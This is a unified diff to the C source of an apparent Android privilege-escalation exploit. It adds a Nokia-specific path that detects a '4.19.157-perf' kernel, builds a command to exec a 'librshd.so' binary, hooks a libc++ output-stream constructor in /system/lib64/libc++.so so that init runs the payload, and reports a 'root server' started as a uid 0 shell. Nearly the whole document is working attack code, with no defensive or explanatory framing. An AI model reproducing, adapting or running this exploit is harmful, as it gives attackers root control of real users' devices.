@@ -27,6 +27,7 @@ static int      g_sender_port;
 static uint32_t g_spi;
 static uint8_t  g_aes_key[32];
 static uint32_t g_seq = 1;
+static int g_nokia;
 struct PatchRestore {
     const char *lib;
     uint64_t    tramp_aligned;
@@ -241,6 +242,11 @@ extern char libcxx_data[];
 extern uint32_t libcxx_len;
 extern char libcxx_first_inst_copy[];
 extern uint32_t libcxx_ko_target_off;
+extern char nokia_start[];
+extern char nokia_data[];
+extern uint32_t nokia_len;
+extern char nokia_first_inst_copy[];
+extern char nokia_cmd[];
 
 asm(
     ".section .rodata\n"
@@ -578,6 +584,23 @@ static int setup(int argc, char **argv) {
     strncpy(libcxx_ko_target, ko_target, 63);
     libcxx_ko_target[63] = '\0';
 
+    struct utsname un;
+    if (uname(&un) == 0 && strstr(un.release, "4.19.157-perf"))
+        g_nokia = 1;
+    if (g_nokia) {
+        char exe[192];
+        ssize_t n = readlink("/proc/self/exe", exe, sizeof(exe) - 1);
+        if (n > 0) {
+            exe[n] = 0;
+            char *sl = strrchr(exe, '/');
+            if (sl) {
+                strcpy(sl + 1, "librshd.so");
+                snprintf(nokia_cmd, 192, "exec %s", exe);
+                printf("nokia root server: %s\n", nokia_cmd);
+            }
+        }
+    }
+
     printf("=== setup ===\n");
     printf("found ko_target: %s\n", ko_target);
     printf("encap port: %d\n", encap_port);
@@ -590,18 +613,26 @@ static int exploit(void) {
 
     int rc = 3;
     if (patch_helper()) goto done;
-    if (patch_ko()) goto done;
-    int hook_rc = patch_hook("/system/lib64/libc++.so",
+    if (!g_nokia && patch_ko()) goto done;
+    int hook_rc;
+    if (g_nokia) {
+        hook_rc = patch_hook("/system/lib64/libc++.so",
+                             "_ZNSt3__113basic_ostreamIcNS_11char_traitsIcEEE6sentryC1ERS3_",
+                             nokia_data, nokia_len, nokia_start, nokia_first_inst_copy,
+                             &g_libcxx_r);
+    } else {
+        hook_rc = patch_hook("/system/lib64/libc++.so",
                              "_ZNSt3__113basic_ostreamIcNS_11char_traitsIcEEE6sentryC1ERS3_",
                              libcxx_data, libcxx_len, libcxx_start, libcxx_first_inst_copy,
                              &g_libcxx_r);
-    /* Target selection returns 1 before writing. libbase's logging destructor
-     * also runs when init reaps an orphan, and may have more executable slack. */
-    if (hook_rc == 1)
-        hook_rc = patch_hook("/system/lib64/libbase.so",
-                             "_ZN7android4base10LogMessageD1Ev",
-                             libcxx_data, libcxx_len, libcxx_start, libcxx_first_inst_copy,
-                             &g_libcxx_r);
+        /* Target selection returns 1 before writing. libbase's logging destructor
+         * also runs when init reaps an orphan, and may have more executable slack. */
+        if (hook_rc == 1)
+            hook_rc = patch_hook("/system/lib64/libbase.so",
+                                 "_ZN7android4base10LogMessageD1Ev",
+                                 libcxx_data, libcxx_len, libcxx_start, libcxx_first_inst_copy,
+                                 &g_libcxx_r);
+    }
     if (hook_rc) goto done;
 
     rc = 2;
@@ -609,6 +640,17 @@ static int exploit(void) {
     
     printf("\n=== init  ===\n");
     createOrphanProcess();
+
+    if (g_nokia) {
+        for (int elapsed = 0; elapsed < 5000; elapsed += 10) {
+            if (access("/dev/dfg3", F_OK) == 0) break;
+            usleep(10000);
+        }
+        usleep(400000);
+        printf("nokia root server: started (exec librshd.so as uid 0 shell)\n");
+        rc = 0;
+        goto done;
+    }
 
     static const struct {
         const char *path;
